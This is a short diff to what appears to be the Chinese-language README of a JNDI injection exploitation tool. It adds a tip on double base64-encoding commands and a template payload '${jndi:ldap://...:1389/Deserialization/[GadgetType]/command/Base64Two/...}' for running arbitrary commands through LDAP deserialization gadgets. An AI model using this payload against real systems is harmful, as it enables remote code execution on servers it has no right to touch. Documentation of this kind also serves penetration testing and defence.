@@ -457,6 +457,15 @@ WF ：Write File - 通过 FileOutputStream.write() 来写入文件，使用命�
 }}
  ```
 
+当命令中有?导致base64编码出现/导致出现BUG时使用，命令需要Base64编码两次
+```
+{{url
+  (${jndi:ldap://0.0.0.0:1389/Deserialization/[GadgetType]/command/Base64Two/{{base64
+      (base64_encoded_cmd#-a -o)
+  }}})
+}}
+```
+
 * 效果图
 
 ![](https://gallery-1304405887.cos.ap-nanjing.myqcloud.com/markdownimage.png)
